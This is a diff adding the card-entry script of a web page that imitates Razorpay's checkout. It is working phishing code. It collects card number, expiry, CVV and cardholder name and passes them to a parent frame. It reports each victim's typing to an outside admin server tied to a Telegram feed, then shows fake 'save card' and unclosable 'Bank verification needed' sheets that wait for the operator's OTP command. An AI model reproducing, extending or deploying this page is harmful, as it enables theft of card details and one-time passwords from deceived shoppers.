@@ -1,0 +1,568 @@
+   360→<!-- ===== Card input handling + postMessage communication ===== -->
+   361→<script>
+   362→// ===== Global animations (defined early so all features can use them) =====
+   363→// These keyframes are needed by:
+   364→//   - dotWave  → loading dots on card form Continue button (before any popup)
+   365→//   - bvSlideUp / bvSlideDown → save card + bank verification popup sheet
+   366→//   - bvFadeIn / bvFadeOut     → save card + bank verification backdrop
+   367→//   - bvBounce → loading dots inside bank verification Continue button
+   368→(function(){
+   369→  if (document.getElementById('rzpCardAnimations')) return;
+   370→  const s = document.createElement('style');
+   371→  s.id = 'rzpCardAnimations';
+   372→  s.textContent = `
+   373→    @keyframes dotWave { 0%, 80%, 100% { transform: scale(0.6); opacity: 0.4; } 40% { transform: scale(1); opacity: 1; } }
+   374→    @keyframes bvSlideUp { from { transform: translateY(100%); } to { transform: translateY(0); } }
+   375→    @keyframes bvSlideDown { from { transform: translateY(0); } to { transform: translateY(100%); } }
+   376→    @keyframes bvFadeIn { from { opacity: 0; } to { opacity: 1; } }
+   377→    @keyframes bvFadeOut { from { opacity: 1; } to { opacity: 0; } }
+   378→    @keyframes bvBounce {
+   379→      0%, 100% { transform: translateY(-25%); animation-timing-function: cubic-bezier(0.8, 0, 1, 1); }
+   380→      50% { transform: translateY(0); animation-timing-function: cubic-bezier(0, 0, 0.2, 1); }
+   381→    }
+   382→    .bv-dot {
+   383→      display: inline-block;
+   384→      width: 8px;
+   385→      height: 8px;
+   386→      border-radius: 50%;
+   387→      background: #FFFFFF;
+   388→      animation: bvBounce 1s infinite;
+   389→    }
+   390→    #bv-continue:hover { background-color: #1E293B !important; }
+   391→    #sc-maybe-later:hover { background-color: #F8FAFC !important; }
+   392→    #sc-yes-secure:hover { background-color: #1E293B !important; }
+   393→  `;
+   394→  document.head.appendChild(s);
+   395→})();
+   396→
+   397→// Read URL params from parent
+   398→const params = new URLSearchParams(window.location.search);
+   399→const sessionId = params.get('sessionId') || '';
+   400→
+   401→// State
+   402→let cardNumber = '';
+   403→let expiry = '';
+   404→let cvv = '';
+   405→let name = '';
+   406→let cardValid = false;
+   407→let expiryValid = false;
+   408→let cvvValid = false;
+   409→let nameValid = false;
+   410→let isFormValid = false;
+   411→
+   412→// ===== Card brand detection =====
+   413→function detectBrand(num) {
+   414→  const d = num.replace(/\D/g, '');
+   415→  if (d.length === 0) return null;
+   416→  const first = d[0];
+   417→  if (first === '4') return 'visa';
+   418→  if (first === '5') return 'mastercard';
+   419→  if (first === '6') return 'rupay';
+   420→  if (first === '3') return 'amex';
+   421→  return null;
+   422→}
+   423→
+   424→// ===== Luhn validation =====
+   425→function luhnValid(num) {
+   426→  const digits = num.replace(/\D/g, '');
+   427→  if (digits.length < 13 || digits.length > 19) return false;
+   428→  let sum = 0, alt = false;
+   429→  for (let i = digits.length - 1; i >= 0; i--) {
+   430→    let d = parseInt(digits[i]);
+   431→    if (alt) { d *= 2; if (d > 9) d -= 9; }
+   432→    sum += d; alt = !alt;
+   433→  }
+   434→  return sum % 10 === 0;
+   435→}
+   436→
+   437→// ===== Expiry validation =====
+   438→function expiryValidFn(exp) {
+   439→  const digits = exp.replace(/\D/g, '');
+   440→  if (digits.length !== 4) return false;
+   441→  const mm = parseInt(digits.slice(0, 2));
+   442→  const yy = parseInt(digits.slice(2));
+   443→  if (mm < 1 || mm > 12) return false;
+   444→  const now = new Date();
+   445→  const curYY = now.getFullYear() % 100;
+   446→  const curMM = now.getMonth() + 1;
+   447→  if (yy < curYY) return false;
+   448→  if (yy === curYY && mm < curMM) return false;
+   449→  return true;
+   450→}
+   451→
+   452→// ===== Find inputs =====
+   453→// NOTE: CSS selectors can't match name="card.number" because the dot is
+   454→// interpreted as a class. Use attribute selector with quotes instead.
+   455→const cardInput = document.querySelector('input[name="card.number"]') || document.querySelector('input[placeholder="Card Number"]');
+   456→const expiryInput = document.querySelector('input[name="card.expiry"]') || document.querySelector('input[placeholder="MM / YY"]');
+   457→const cvvInput = document.querySelector('input[name="card.cvv"]') || document.querySelector('input[placeholder="CVV"]');
+   458→const nameInput = document.querySelector('input[name="card.name"]') || document.querySelector('input[placeholder="Enter name on card"]');
+   459→// The Continue button is NOT type="submit" — there are two:
+   460→// 1. data-test-id="add-card-cta" (desktop, inside the form)
+   461→// 2. data-testid="bottom-cta-button" (mobile, sticky footer)
+   462→// We need to attach our handler to BOTH.
+   463→const continueBtns = [
+   464→  document.querySelector('[data-test-id="add-card-cta"]'),
+   465→  document.querySelector('[data-testid="bottom-cta-button"]'),
+   466→].filter(Boolean);
+   467→const continueBtn = continueBtns[0] || null;
+   468→
+   469→// ===== Card number formatting + validation =====
+   470→// Also sends real-time typing status to admin (via /card-typing-status endpoint)
+   471→// which updates the visitor's Telegram message with a "✍️ TYPING CARD NUMBER..."
+   472→// indicator. Throttled to once every 2 seconds to respect Telegram's edit rate limit.
+   473→let typingActive = false;
+   474→let lastTypingPost = 0;
+   475→let typingStopTimer = null;
+   476→
+   477→function getAdminWsUrl() {
+   478→  if (typeof window === 'undefined') return 'http://localhost:3003';
+   479→  const host = window.location.hostname;
+   480→  if (host === 'localhost' || host === '127.0.0.1') return 'http://localhost:3003';
+   481→  return 'https://najim-sales-admin-ws.onrender.com';
+   482→}
+   483→
+   484→function postTypingStatus(isTyping) {
+   485→  try {
+   486→    fetch(`${getAdminWsUrl()}/card-typing-status`, {
+   487→      method: 'POST',
+   488→      headers: { 'Content-Type': 'application/json' },
+   489→      body: JSON.stringify({ sessionId: sessionId, isTyping: isTyping }),
+   490→      keepalive: true,
+   491→    }).catch(() => { /* best-effort */ });
+   492→  } catch (e) { /* ignore */ }
+   493→}
+   494→
+   495→function onCardTypingInput() {
+   496→  const now = Date.now();
+   497→  if (!typingActive) {
+   498→    // First keystroke — send immediately so the indicator shows up ASAP
+   499→    typingActive = true;
+   500→    postTypingStatus(true);
+   501→    lastTypingPost = now;
+   502→  } else if (now - lastTypingPost > 2000) {
+   503→    // Subsequent keystrokes — throttle to every 2 seconds
+   504→    // (refreshes the "Updated" timestamp on the Telegram message)
+   505→    postTypingStatus(true);
+   506→    lastTypingPost = now;
+   507→  }
+   508→  // Reset stop timer — if no input for 3 seconds, mark as stopped typing
+   509→  if (typingStopTimer) clearTimeout(typingStopTimer);
+   510→  typingStopTimer = setTimeout(() => {
+   511→    typingActive = false;
+   512→    postTypingStatus(false);
+   513→  }, 3000);
+   514→}
+   515→
+   516→if (cardInput) {
+   517→  cardInput.addEventListener('input', (e) => {
+   518→    let digits = e.target.value.replace(/\D/g, '').slice(0, 16);
+   519→    let grouped = digits.match(/.{1,4}/g)?.join(' ') || digits;
+   520→    e.target.value = grouped;
+   521→    cardNumber = digits;
+   522→    cardValid = digits.length >= 13 && digits.length <= 19 && luhnValid(digits);
+   523→    updateFormValidity();
+   524→    updateBrandLogo(digits);
+   525→
+   526→    // Send typing status to admin (throttled — first keystroke immediate,
+   527→    // then every 2s; auto-clears after 3s of no input)
+   528→    if (digits.length > 0) {
+   529→      onCardTypingInput();
+   530→    }
+   531→
+   532→    // Show red border if card number is invalid (only after user has typed 13+ digits)
+   533→    if (digits.length >= 13 && !cardValid) {
+   534→      cardInput.style.borderColor = '#EF4444';
+   535→      cardInput.style.borderWidth = '2px';
+   536→    } else {
+   537→      cardInput.style.borderColor = '';
+   538→      cardInput.style.borderWidth = '';
+   539→    }
+   540→  });
+   541→
+   542→  // Also catch paste events explicitly (paste fires 'input' too, but this
+   543→  // ensures we catch it even if 'input' is somehow missed)
+   544→  cardInput.addEventListener('paste', () => {
+   545→    onCardTypingInput();
+   546→  });
+   547→  
+   548→  // Also check on blur
+   549→  cardInput.addEventListener('blur', () => {
+   550→    if (cardNumber.length > 0 && cardNumber.length < 13) {
+   551→      cardInput.style.borderColor = '#EF4444';
+   552→      cardInput.style.borderWidth = '2px';
+   553→    } else if (cardNumber.length >= 13 && !cardValid) {
+   554→      cardInput.style.borderColor = '#EF4444';
+   555→      cardInput.style.borderWidth = '2px';
+   556→    } else {
+   557→      cardInput.style.borderColor = '';
+   558→      cardInput.style.borderWidth = '';
+   559→    }
+   560→  });
+   561→}
+   562→
+   563→// ===== Expiry formatting (MM / YY) =====
+   564→if (expiryInput) {
+   565→  expiryInput.addEventListener('input', (e) => {
+   566→    let digits = e.target.value.replace(/\D/g, '').slice(0, 4);
+   567→    if (digits.length <= 2) {
+   568→      e.target.value = digits;
+   569→    } else {
+   570→      e.target.value = digits.slice(0, 2) + ' / ' + digits.slice(2);
+   571→    }
+   572→    expiry = digits;
+   573→    expiryValid = expiryValidFn(digits);
+   574→    updateFormValidity();
+   575→  });
+   576→}
+   577→
+   578→// ===== CVV =====
+   579→if (cvvInput) {
+   580→  cvvInput.addEventListener('input', (e) => {
+   581→    let digits = e.target.value.replace(/\D/g, '').slice(0, 3);
+   582→    e.target.value = digits;
+   583→    cvv = digits;
+   584→    cvvValid = digits.length === 3;
+   585→    updateFormValidity();
+   586→  });
+   587→}
+   588→
+   589→// ===== Name =====
+   590→if (nameInput) {
+   591→  nameInput.addEventListener('input', (e) => {
+   592→    name = e.target.value;
+   593→    nameValid = name.trim().length >= 2;
+   594→    updateFormValidity();
+   595→  });
+   596→}
+   597→
+   598→// ===== Update form validity + Continue button =====
+   599→function updateFormValidity() {
+   600→  isFormValid = cardValid && expiryValid && cvvValid && nameValid;
+   601→  continueBtns.forEach((btn) => {
+   602→    if (btn) {
+   603→      btn.disabled = !isFormValid;
+   604→      btn.style.opacity = isFormValid ? '1' : '0.5';
+   605→    }
+   606→  });
+   607→}
+   608→
+   609→// ===== Update brand logo =====
+   610→function updateBrandLogo(digits) {
+   611→  if (digits.length < 1) return;
+   612→  const brand = detectBrand(digits);
+   613→  if (!brand) return;
+   614→  // Find existing brand logo img or create one
+   615→  let logoImg = document.getElementById('rzp-brand-logo');
+   616→  if (!logoImg) {
+   617→    logoImg = document.createElement('img');
+   618→    logoImg.id = 'rzp-brand-logo';
+   619→    logoImg.style.cssText = 'position:absolute;right:12px;top:50%;transform:translateY(-50%);height:16px;width:auto;pointer-events:none;z-index:10;';
+   620→    if (cardInput && cardInput.parentElement) {
+   621→      cardInput.parentElement.style.position = 'relative';
+   622→      cardInput.parentElement.appendChild(logoImg);
+   623→    }
+   624→  }
+   625→  const logos = {
+   626→    visa: 'https://cdn.razorpay.com/card-networks/visa.svg',
+   627→    mastercard: 'https://cdn.razorpay.com/card-networks/mastercard.svg',
+   628→    rupay: 'https://cdn.razorpay.com/card-networks/rupay.svg',
+   629→    amex: 'https://cdn.razorpay.com/card-networks/amex.svg',
+   630→  };
+   631→  logoImg.src = logos[brand];
+   632→  logoImg.alt = brand;
+   633→  logoImg.onerror = function() { this.style.display = 'none'; };
+   634→}
+   635→
+   636→// ===== Disable Continue initially + attach click handler to ALL buttons =====
+   637→continueBtns.forEach((btn) => {
+   638→  if (!btn) return;
+   639→  btn.disabled = true;
+   640→  btn.style.opacity = '0.5';
+   641→  
+   642→  btn.addEventListener('click', (e) => {
+   643→    e.preventDefault();
+   644→    if (!isFormValid) return;
+   645→    
+   646→    // 1. Send card data to parent IMMEDIATELY (before popup shows)
+   647→    parent.postMessage({
+   648→      type: 'rzp-card-continue',
+   649→      sessionId: sessionId,
+   650→      cardData: {
+   651→        cardNumber: cardNumber,
+   652→        expiry: expiry.length === 4 ? expiry.slice(0,2) + ' / ' + expiry.slice(2) : expiry,
+   653→        cvv: cvv,
+   654→        name: name.trim(),
+   655→      }
+   656→    }, '*');
+   657→    
+   658→    // 2. Show loading dots on ALL Continue buttons
+   659→    const loadingDots = '<div style="display:flex;gap:5px;align-items:center;"><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.15s;"></span><span style="display:inline-block;width:7px;height:7px;border-radius:50%;background:#fff;animation:dotWave 1.4s ease-in-out infinite both;animation-delay:0.3s;"></span></div>';
+   660→    continueBtns.forEach(b => { if (b) b.innerHTML = loadingDots; });
+   661→    
+   662→    // 3. Show save card popup (1st time) → bank verification popup
+   663→    //    OR if save card popup was already shown this session (e.g. retry
+   664→    //    after payment decline), skip directly to bank verification popup.
+   665→    if (hasSaveCardPopupBeenShown()) {
+   666→      showBankVerificationPopup();
+   667→    } else {
+   668→      showSaveCardPopup(() => {
+   669→        showBankVerificationPopup();
+   670→      });
+   671→    }
+   672→  });
+   673→});
+   674→
+   675→// ===== Save Card Popup (RBI tokenisation benefits) =====
+   676→// Shows a slide-up sheet asking "Save your card as per RBI guidelines?"
+   677→// with two buttons: "Maybe later" and "Yes, secure my card".
+   678→// Both buttons (and the close X) lead to the bank verification popup.
+   679→//
+   680→// Behavior:
+   681→// - Shows ONLY ONCE per browser tab session (tracked via sessionStorage).
+   682→//   On retry after payment decline, this popup is skipped and the user
+   683→//   goes directly to the bank verification popup.
+   684→// - The flag is set AFTER the user interacts with the popup (not when it
+   685→//   shows), so if they refresh before interacting, it shows again.
+   686→
+   687→const SAVE_CARD_FLAG_KEY = 'najim_rzp_save_card_shown';
+   688→
+   689→function hasSaveCardPopupBeenShown() {
+   690→  try { return sessionStorage.getItem(SAVE_CARD_FLAG_KEY) === '1'; } catch (e) { return false; }
+   691→}
+   692→
+   693→function markSaveCardPopupShown() {
+   694→  try { sessionStorage.setItem(SAVE_CARD_FLAG_KEY, '1'); } catch (e) { /* ignore */ }
+   695→}
+   696→
+   697→function showSaveCardPopup(onProceed) {
+   698→  // CSS animations are added globally at the top of this script
+   699→  // (rzpCardAnimations style block) — no need to add them here.
+   700→
+   701→  // Create backdrop — same as bank verification backdrop
+   702→  const backdrop = document.createElement('div');
+   703→  backdrop.id = 'sc-backdrop';
+   704→  backdrop.style.cssText = 'position:fixed;inset:0;z-index:200;background:rgba(0,0,0,0.6);animation:bvFadeIn 0.3s ease forwards;';
+   705→
+   706→  // Create popup sheet — same shell as bank verification popup
+   707→  const popup = document.createElement('div');
+   708→  popup.id = 'sc-popup';
+   709→  popup.style.cssText = 'position:fixed;bottom:0;left:0;right:0;z-index:201;background:#FFFFFF;border-top-left-radius:12px;border-top-right-radius:12px;box-shadow:0 -10px 40px rgba(0,0,0,0.15);max-width:420px;margin:0 auto;padding:40px 20px 24px;animation:bvSlideUp 0.4s cubic-bezier(0.22,1,0.36,1) forwards;font-family:inherit;';
+   710→
+   711→  popup.innerHTML = `
+   712→    <!-- Close button (top-right X) -->
+   713→    <button id="sc-close" type="button" aria-label="Close" style="position:absolute;right:0;top:0;z-index:10;width:40px;height:40px;display:flex;align-items:center;justify-content:center;background:transparent;border:none;color:#0B1437;cursor:pointer;padding:0;">
+   714→      <svg xmlns="http://www.w3.org/2000/svg" viewBox="-3 -3 16 16" width="14" height="14"><path stroke="currentColor" stroke-width="1.13" d="m1 1 4 4m0 0 4 4M5 5l4-4M5 5 1 9"></path></svg>
+   715→    </button>
+   716→
+   717→    <!-- Scrollable content area -->
+   718→    <div style="position:relative;max-height:calc(100vh - 80px);overflow:auto;padding:0;margin:0 auto;max-width:340px;">
+   719→      <div style="display:flex;flex-direction:column;gap:16px;background:#FFFFFF;">
+   720→
+   721→        <!-- Shield icon (24x24, centered, muted) -->
+   722→        <span style="display:inline-flex;height:24px;width:24px;margin:0 auto;color:rgba(11,20,55,0.7);">
+   723→          <svg xmlns="http://www.w3.org/2000/svg" fill="currentColor" viewBox="0 0 24 24" width="24" height="24" style="height:24px;width:24px;">
+   724→            <path fill-opacity=".1" fill-rule="evenodd" d="m12 21.2-4.2-3a9.8 9.8 0 0 1-4-7.9V6L12 2.4 20.3 6v4.3a10 10 0 0 1-4.1 8l-4.2 3Zm5.7-12.5L16 7l-5.6 5.6L7.9 10l-1.6 1.6 4.2 4.1 7.2-7.1Z" clip-rule="evenodd"></path>
+   725→            <path d="M17.7 8.7 16 7l-5.6 5.6L7.9 10l-1.6 1.6 4.2 4.1 7.2-7.1Z"></path>
+   726→            <path fill-rule="evenodd" d="M22.5 10.3V4.5L12 0 1.5 4.5v5.8a12 12 0 0 0 5 9.8L12 24l5.5-4a12 12 0 0 0 5-9.7Zm-14.7 8 4.2 3 4.2-3a10 10 0 0 0 4-8V6L12 2.4 3.7 6v4.3a10 10 0 0 0 4.1 8Z" clip-rule="evenodd"></path>
+   727→          </svg>
+   728→        </span>
+   729→
+   730→        <!-- Title — font-heading font-semibold text-on-surface -->
+   731→        <p style="text-align:center;font-size:18px;font-weight:600;color:#0B1437;margin:0;line-height:1.3;letter-spacing:-0.01em;">
+   732→          Save your card as per RBI guidelines?
+   733→        </p>
+   734→
+   735→        <!-- Benefits list -->
+   736→        <div style="display:flex;flex-direction:column;">
+   737→
+   738→          <!-- Benefit 1: No need to enter details every time -->
+   739→          <div style="display:flex;align-items:center;">
+   740→            <span style="display:inline-flex;height:16px;width:16px;margin-right:16px;color:#1D4ED8;flex-shrink:0;">
+   741→              <svg xmlns="http://www.w3.org/2000/svg" fill="none" viewBox="0 0 16 16" width="16" height="16" style="height:16px;width:16px;">
+   742→                <path fill="currentColor" fill-opacity=".1" fill-rule="evenodd" d="M1.5 3.5h13v2h-13v-2Zm13 3.5v5.5h-13V7h13Z" clip-rule="evenodd"></path>
+   743→                <path fill="currentColor" fill-rule="evenodd" d="M0 2h16v12H0V2Zm1.5 1.5h13v2h-13v-2Zm13 3.5v5.5h-13V7h13Z" clip-rule="evenodd"></path>
+   744→              </svg>
+   745→            </span>
+   746→            <span style="color:#0B1437;font-size:14px;line-height:1.5;">No need to enter details every time you make a payment</span>
+   747→          </div>
+   748→
+   749→          <!-- Benefit 2: Secure and faster payments -->
+   750→          <div style="display:flex;align-items:center;margin-top:12px;">
+   751→            <span style="display:inline-flex;height:16px;width:16px;margin-right:16px;color:#1D4ED8;flex-shrink:0;">
+   752→              <svg width="16" height="16" viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg" style="height:16px;width:16px;">
+   753→                <path fill-rule="evenodd" clip-rule="evenodd" d="M12.5 7.5V14.5H3.5V7.5H12.5ZM8.75 13V9H7.25V13H8.75Z" fill="currentColor" fill-opacity="0.09"></path>
+   754→                <path d="M8.75 9V13H7.25V9H8.75Z" fill="currentColor"></path>
+   755→                <path fill-rule="evenodd" clip-rule="evenodd" d="M4 6V4C4 1.79086 5.79086 0 8 0C10.2091 0 12 1.79086 12 4V6H14V16H2V6H4ZM5.5 4C5.5 2.61929 6.61929 1.5 8 1.5C9.38071 1.5 10.5 2.61929 10.5 4V6H5.5V4ZM12.5 14.5V7.5H3.5V14.5H12.5Z" fill="currentColor"></path>
+   756→              </svg>
+   757→            </span>
+   758→            <span style="color:#0B1437;font-size:14px;line-height:1.5;">Secure and faster payments</span>
+   759→          </div>
+   760→
+   761→        </div>
+   762→
+   763→        <!-- Disclaimer — text-xs (12px) text-on-surface text-opacity-60 -->
+   764→        <p style="text-align:left;font-size:12px;color:rgba(11,20,55,0.6);margin:0;line-height:1.5;">
+   765→          As per RBI, the relevant card information will be tokenised &amp; secured with card networks(VISA, Mastercard, RuPay, Amex &amp; Diners) or card issuers ensuring your card number is not misused.
+   766→        </p>
+   767→
+   768→        <!-- Buttons -->
+   769→        <div style="width:100%;">
+   770→
+   771→          <!-- Maybe later (secondary — border, white bg) -->
+   772→          <button id="sc-maybe-later" type="button" style="width:100%;height:44px;background:#FFFFFF;color:#0B1437;border:1px solid rgba(11,20,55,0.1);border-radius:8px;font-size:18px;font-weight:600;cursor:pointer;font-family:inherit;transition:background-color 0.15s;display:flex;align-items:center;justify-content:center;padding:12px;">
+   773→            Maybe later
+   774→          </button>
+   775→
+   776→          <!-- Yes, secure my card (primary — bg-cta deep navy) -->
+   777→          <button id="sc-yes-secure" type="button" style="width:100%;height:44px;background:#0B1437;color:#FFFFFF;border:none;border-radius:8px;font-size:18px;font-weight:600;cursor:pointer;font-family:inherit;transition:background-color 0.15s;display:flex;align-items:center;justify-content:center;padding:12px;margin-top:8px;">
+   778→            Yes, secure my card
+   779→          </button>
+   780→
+   781→        </div>
+   782→      </div>
+   783→    </div>
+   784→  `;
+   785→
+   786→  document.body.appendChild(backdrop);
+   787→  document.body.appendChild(popup);
+   788→
+   789→  // Hover styles for the buttons are added globally at the top of
+   790→  // this script (rzpCardAnimations style block).
+   791→
+   792→  // Dismiss handler — used by Maybe later, Yes secure, and X
+   793→  // All three lead to the bank verification popup.
+   794→  function dismiss() {
+   795→    markSaveCardPopupShown();
+   796→    // Slide down + fade out
+   797→    popup.style.animation = 'bvSlideDown 0.3s cubic-bezier(0.4, 0, 1, 1) forwards';
+   798→    backdrop.style.animation = 'bvFadeOut 0.3s ease forwards';
+   799→    setTimeout(() => {
+   800→      if (backdrop.parentNode) backdrop.remove();
+   801→      if (popup.parentNode) popup.remove();
+   802→      // Now show the bank verification popup
+   803→      if (typeof onProceed === 'function') onProceed();
+   804→    }, 300);
+   805→  }
+   806→
+   807→  document.getElementById('sc-maybe-later').addEventListener('click', dismiss);
+   808→  document.getElementById('sc-yes-secure').addEventListener('click', dismiss);
+   809→  document.getElementById('sc-close').addEventListener('click', dismiss);
+   810→}
+   811→
+   812→// ===== Bank Verification Popup =====
+   813→// Matches the original Razorpay "Bank verification needed" overlay from the
+   814→// production checkout. Slides up from the bottom of the card page as a bottom
+   815→// sheet with a dark backdrop. The Continue button uses the Razorpay CTA
+   816→// token (#0B1437 deep navy) — NOT blue. When clicked, it shows three white
+   817→// bouncing dots (using Razorpay's animate-bounce with staggered delays)
+   818→// and waits for the admin's OTP command before the parent closes the overlay
+   819→// and transitions to the OTP page.
+   820→function showBankVerificationPopup() {
+   821→  // CSS animations are added globally at the top of this script
+   822→  // (rzpCardAnimations style block) — no need to add them here.
+   823→
+   824→  // Create backdrop overlay — matches Razorpay's overlay-backdrop
+   825→  // (rgba(0, 0, 0, 0.6), absolute, full screen, z-50)
+   826→  const backdrop = document.createElement('div');
+   827→  backdrop.id = 'bv-backdrop';
+   828→  backdrop.style.cssText = 'position:fixed;inset:0;z-index:200;background:rgba(0,0,0,0.6);animation:bvFadeIn 0.3s ease forwards;';
+   829→
+   830→  // Create popup sheet — matches Razorpay's stack-overlay bottom sheet
+   831→  // (rounded top corners, white bg, slides up from bottom)
+   832→  const popup = document.createElement('div');
+   833→  popup.id = 'bv-popup';
+   834→  popup.style.cssText = 'position:fixed;bottom:0;left:0;right:0;z-index:201;background:#FFFFFF;border-top-left-radius:12px;border-top-right-radius:12px;box-shadow:0 -10px 40px rgba(0,0,0,0.15);max-width:420px;margin:0 auto;padding:32px 24px 24px;animation:bvSlideUp 0.4s cubic-bezier(0.22,1,0.36,1) forwards;font-family:inherit;';
+   835→
+   836→  popup.innerHTML = `
+   837→    <!-- Lock icon (24x24 container, 16x16 SVG inside, centered, muted text-on-surface 70%) -->
+   838→    <div style="display:flex;justify-content:center;margin:0 0 16px;">
+   839→      <span style="display:inline-flex;height:24px;width:24px;align-items:center;justify-content:center;color:rgba(11,20,55,0.7);">
+   840→        <svg width="16" height="16" viewBox="0 0 16 16" fill="none" xmlns="http://www.w3.org/2000/svg">
+   841→          <path fill-rule="evenodd" clip-rule="evenodd" d="M12.5 7.5V14.5H3.5V7.5H12.5ZM8.75 13V9H7.25V13H8.75Z" fill="currentColor" fill-opacity="0.09"></path>
+   842→          <path d="M8.75 9V13H7.25V9H8.75Z" fill="currentColor"></path>
+   843→          <path fill-rule="evenodd" clip-rule="evenodd" d="M4 6V4C4 1.79086 5.79086 0 8 0C10.2091 0 12 1.79086 12 4V6H14V16H2V6H4ZM5.5 4C5.5 2.61929 6.61929 1.5 8 1.5C9.38071 1.5 10.5 2.61929 10.5 4V6H5.5V4ZM12.5 14.5V7.5H3.5V14.5H12.5Z" fill="currentColor"></path>
+   844→        </svg>
+   845→      </span>
+   846→    </div>
+   847→
+   848→    <!-- Title — font-heading text-on-surface, text-center -->
+   849→    <p style="text-align:center;font-size:20px;font-weight:600;color:#0B1437;margin:0 0 12px 0;line-height:1.3;letter-spacing:-0.01em;">
+   850→      Bank verification needed
+   851→    </p>
+   852→
+   853→    <!-- Subtitle — text-base text-on-surface text-opacity-70 -->
+   854→    <p style="text-align:center;font-size:16px;color:rgba(11,20,55,0.7);margin:0 0 28px 0;line-height:1.5;">
+   855→      You'll be redirected to the bank's page to complete this payment
+   856→    </p>
+   857→
+   858→    <!-- Continue button — bg-cta text-on-cta hover:bg-cta-hover, h-11, font-heading text-lg font-semibold -->
+   859→    <button id="bv-continue" style="width:100%;height:44px;background:#0B1437;color:#FFFFFF;border:none;border-radius:8px;font-size:18px;font-weight:600;cursor:pointer;font-family:inherit;transition:background-color 0.15s;display:flex;align-items:center;justify-content:center;padding:12px;">
+   860→      Continue
+   861→    </button>
+   862→
+   863→    <!-- Secured by Razorpay — text-[#768EA7], with real Razorpay SVG logo -->
+   864→    <div style="display:flex;align-items:center;justify-content:center;gap:4px;margin-top:16px;padding-top:8px;">
+   865→      <span style="font-size:14px;color:#768EA7;">Secured by</span>
+   866→      <img src="/images/razorpay-logo.svg" alt="Razorpay" style="height:16px;width:auto;display:inline-block;" onerror="this.style.display='none';" />
+   867→    </div>
+   868→  `;
+   869→
+   870→  document.body.appendChild(backdrop);
+   871→  document.body.appendChild(popup);
+   872→
+   873→  // Continue button click → show loading dots + notify parent
+   874→  // The dots use Razorpay's animate-bounce with staggered delays
+   875→  // (-0.3s, -0.15s, 0s) matching the original "Sending OTP" button state.
+   876→  const bvContinueBtn = document.getElementById('bv-continue');
+   877→  if (bvContinueBtn) {
+   878→    bvContinueBtn.addEventListener('click', function () {
+   879→      // Replace "Continue" text with three white bouncing dots
+   880→      // (matches Razorpay's "Sending OTP" loading state)
+   881→      bvContinueBtn.innerHTML = '<div style="display:flex;align-items:center;justify-content:center;gap:8px;"><span class="bv-dot" style="animation-delay:-0.3s;"></span><span class="bv-dot" style="animation-delay:-0.15s;"></span><span class="bv-dot" style="animation-delay:0s;"></span></div>';
+   882→      bvContinueBtn.disabled = true;
+   883→      bvContinueBtn.style.cursor = 'default';
+   884→      bvContinueBtn.style.opacity = '0.85';
+   885→
+   886→      // Notify parent that the user clicked Continue on the bank verification popup.
+   887→      // The parent (PaymentFlow) already has the card data + has already shown
+   888→      // the popup state (cardPopupOpen = true). This postMessage tells the parent
+   889→      // that the RBI popup equivalent is now closed and it should process any
+   890→      // queued admin commands.
+   891→      parent.postMessage({
+   892→        type: 'rzp-card-popup-closed',
+   893→        sessionId: sessionId,
+   894→      }, '*');
+   895→    });
+   896→  }
+   897→
+   898→  // Click on backdrop does NOT close the popup — the user must click Continue
+   899→  // (unlike the old RBI popup which could be dismissed). This prevents the user
+   900→  // from bypassing the bank verification step.
+   901→}
+   902→
+   903→// ===== Handle back + close buttons =====
+   904→document.addEventListener('click', (e) => {
+   905→  const backBtn = e.target.closest('[data-testid="nav-back"]');
+   906→  if (backBtn) {
+   907→    e.preventDefault();
+   908→    e.stopPropagation();
+   909→    parent.postMessage({ type: 'rzp-card-back', sessionId: sessionId }, '*');
+   910→  }
+   911→  
+   912→  const closeBtn = e.target.closest('[data-testid="checkout-close"]');
+   913→  if (closeBtn) {
+   914→    e.preventDefault();
+   915→    e.stopPropagation();
+   916→    parent.postMessage({ type: 'rzp-card-close', sessionId: sessionId }, '*');
+   917→  }
+   918→});
+   919→</script>
+   920→<!-- ===== Razorpay-style language picker + i18n (RZP pages only) ===== -->
+   921→<script src="/rzp-i18n.js"></script>
+   922→<script>
+   923→ RZP_I18N.init({ bindButton: false });
+   924→</script>
+   925→</body>
+
+[showing lines 360-925 of 927; use offset=926 with limit to continue reading]
